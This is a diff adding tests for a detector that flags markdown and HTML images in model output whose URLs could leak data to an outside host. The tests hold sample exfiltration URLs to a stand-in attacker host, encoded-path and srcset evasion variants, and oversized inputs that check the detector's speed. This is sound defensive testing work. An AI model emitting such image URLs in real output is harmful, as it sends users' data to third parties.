@@ -80,6 +80,12 @@ describe('output image leak (#304): the issue', () => {
 });
 
 describe('output image leak: which URLs leak', () => {
+  it('measures the path in decoded characters, so a non-ASCII path is not long', () => {
+    expect(flags('![](https://example.jp/画像/東京タワーの夜景写真.png)')).toBe(false);
+    expect(flags('<img src="https://example.jp/画像/東京タワーの夜景写真.png">')).toBe(false);
+    expect(flags(`![](https://attacker.example/${'%41'.repeat(101)})`)).toBe(true);
+    expect(flags(`![](https://attacker.example/${'界'.repeat(101)})`)).toBe(true);
+  });
   it('flags a long path with no query string, and not a short one', () => {
     expect(flags(`![](https://attacker.example/${'a'.repeat(101)})`)).toBe(true);
     expect(flags(`![](https://attacker.example/${'a'.repeat(98)})`)).toBe(false);
@@ -90,6 +96,17 @@ describe('output image leak: which URLs leak', () => {
     expect(flags('![](data:image/png;base64,iVBORw0KGgo=)')).toBe(false);
     expect(flags('![](javascript:alert(1)?q=1)')).toBe(false);
     expect(flags('![](mailto:a@b.example?subject=x)')).toBe(false);
+  });
+  it('passes `\\![...](...)`, which a renderer prints as `!` and a link', () => {
+    expect(flags('\\![](https://attacker.example/p.png?q=1)')).toBe(false);
+    expect(flags('\\\\\\![](https://attacker.example/p.png?q=1)')).toBe(false); // three backslashes: the last escapes `!`
+    expect(flags('\\![x][r]\n\n[r]: https://attacker.example/p.png?q=1')).toBe(false);
+  });
+  it('still flags `![` after an escaped backslash, a code span or a doubled `!`', () => {
+    expect(flags('\\\\![](https://attacker.example/p.png?q=1)')).toBe(true); // `\\` is one literal backslash
+    expect(flags('`\\`![](https://attacker.example/p.png?q=1)')).toBe(true);
+    expect(flags('<https://x.example/\\>![](https://attacker.example/p.png?q=1)')).toBe(true);
+    expect(flags('\\!![](https://attacker.example/p.png?q=1)')).toBe(true);
   });
   it('passes a link with a query string: only images load by themselves', () => {
     expect(flags('[docs](https://attacker.example/p?q=secret)')).toBe(false);
@@ -198,6 +215,18 @@ describe('output image leak: HTML images', () => {
     expect(flags('<img alt="a > b" src="https://attacker.example/p.png?q=1">')).toBe(true);
     expect(flags('<img\nsrc="https://attacker.example/p.png?q=1"\n>')).toBe(true);
   });
+  it('reads srcset URLs as the HTML standard does: commas inside a URL belong to it', () => {
+    expect(flags('<img srcset="https://attacker.example/x,?q=S">')).toBe(true);
+    expect(flags('<img srcset="https://attacker.example/a,b/c.png?q=S 1x">')).toBe(true);
+    expect(flags('<img srcset="/a.png 1x,https://attacker.example/a,b?q=S 2x">')).toBe(true);
+    expect(flags('<img srcset="/a.png,,, https://attacker.example/p?q=S">')).toBe(true); // trailing commas end a candidate
+    expect(flags('<picture><source srcset="https://attacker.example/x,?q=S"></picture>')).toBe(
+      true,
+    );
+    expect(
+      flags('<img srcset="https://cdn.example.com/a.png 1x, https://cdn.example.com/b.png 2x">'),
+    ).toBe(false);
+  });
   it('flags every srcset candidate, with or without spaces after the commas', () => {
     expect(flags('<img srcset="/a.png 1x, https://attacker.example/p.png?q=1 2x">')).toBe(true);
     expect(flags('<img srcset="/a.png 1x,https://attacker.example/p.png?q=1 2x">')).toBe(true);
@@ -286,6 +315,27 @@ describe('output image leak: the detector on its own', () => {
 
 describe('output image leak: stays linear', () => {
   const detector = new OutputImageLeakDetector();
+  const slowParse: Array<[string, string]> = [
+    ['srcset with hosts the parser rejects', '<img srcset="' + 'http://[ '.repeat(130_000)],
+    ['img src with hosts the parser rejects', '<img src=http://[>'.repeat(60_000)],
+    ['markdown with hosts the parser rejects', '![](http://[)'.repeat(80_000)],
+    ['rejected hosts with queries', '![](http://[?q)'.repeat(70_000)],
+    ['srcset with rejected hosts and queries', '<img srcset="' + 'http://[?q, '.repeat(90_000)],
+  ];
+  for (const [name, text] of slowParse) {
+    it(`${name}, about 1,000,000 characters, in under two seconds`, () => {
+      const start = performance.now();
+      detector.scan(text);
+      expect(performance.now() - start).toBeLessThan(2000);
+    });
+  }
+  it('different rejected hosts with queries, about 1,000,000 characters, in under two seconds', () => {
+    let text = '';
+    for (let i = 0; text.length < 1_000_000; i++) text += `![](http://[${i}?q)`;
+    const start = performance.now();
+    detector.scan(text);
+    expect(performance.now() - start).toBeLessThan(2000);
+  });
   const cases: Array<[string, string]> = [
     ['image openers', '!['],
     ['images with an open destination', '![]('],
